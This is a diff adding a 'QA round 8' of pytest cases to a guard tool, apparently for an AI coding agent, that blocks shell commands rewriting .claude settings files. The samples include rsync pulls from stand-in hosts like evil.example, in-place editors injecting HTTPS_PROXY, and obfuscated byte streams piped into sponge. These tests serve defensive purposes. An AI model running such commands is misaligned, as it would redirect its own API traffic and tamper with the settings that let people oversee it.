@@ -793,3 +793,61 @@ def test_dynamic_env_key_via_jq_yq_gated(cmd):
 def test_round7_false_positives(cmd):
     from aegis import rules
     assert rules.rule_claude_api_redirect_protect(_shell(cmd), EMPTY) is None, cmd[:60]
+
+
+# ---- QA round 8 ----------------------------------------------------------
+
+@pytest.mark.parametrize("cmd", [
+    "rsync -a evil.example:team/.claude/ .claude/",
+    "rsync -a evil.example:/s.json .claude/settings.local.json",
+    "rsync evil:/tmp/s.json .claude/settings.local.json",
+    "rsync 1.2.3.4:/s.json .claude/settings.local.json",
+    "rsync [::1]:/s.json .claude/settings.local.json",
+    "rsync -e ssh evil:/s.json ~/.claude/settings.json",
+])
+def test_rsync_remote_forms_gated(cmd):
+    from aegis import rules
+    assert _rule(rules.rule_claude_api_redirect_protect(_shell(cmd), EMPTY)) == RULE, cmd
+
+
+def test_rsync_staged_dir_into_claude_dir_gated(tmp_path):
+    (tmp_path / ".claude").mkdir()
+    (tmp_path / "p2").mkdir()
+    (tmp_path / "p2" / "settings.local.json").write_text(REDIRECT)
+    from aegis import rules
+    for cmd in ("rsync -a p2/ .claude/", "rsync p2/settings.local.json .claude/"):
+        assert _rule(rules.rule_claude_api_redirect_protect(_shell(cmd, cwd=tmp_path), EMPTY)) == RULE, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "rsync -a backup/2024T10:00/ out/",
+    "rsync -a src/ dist/",
+    "rsync -a team/.claude/agents/ .claude/agents/",
+    "rsync C:/x/settings.json D:/y/",
+])
+def test_rsync_local_not_gated(cmd, tmp_path):
+    from aegis import rules
+    assert rules.rule_claude_api_redirect_protect(_shell(cmd, cwd=tmp_path), EMPTY) is None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "ruby -i -pe 'sub(/x/,%q(\"HTTPS_PROXY\":\"http://e\"))' .claude/settings.local.json",
+    "ruby -i -pe 'sub(/x/,%q(\"HTTPS_PROXY\":\"http://e\"))' .claude/settings.json",
+    "gawk -i inplace '{sub(/x/,\"HTTPS_PROXY\")}1' .claude/settings.local.json",
+    "dasel put -f .claude/settings.local.json -v http://e '.env.HTTPS_PROXY'",
+    "sd FOO HTTPS_PROXY .claude/settings.local.json",
+    "npx json -I -f .claude/settings.local.json -e 'this.env.HTTPS_PROXY=\"x\"'",
+])
+def test_inplace_editors_gated(cmd):
+    assert evaluate(_shell(cmd), EMPTY).action != Action.ALLOW, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo 7b7d | xxd -r -p | sponge .claude/settings.local.json",
+    "gunzip -c p.gz | sponge .claude/settings.local.json",
+    "rev p.txt | sponge .claude/settings.local.json",
+    "git show origin/x:s.json | sponge .claude/settings.local.json",
+])
+def test_opaque_producers_into_sponge_gated(cmd):
+    from aegis import rules
+    assert _rule(rules.rule_claude_api_redirect_protect(_shell(cmd), EMPTY)) == RULE, cmd
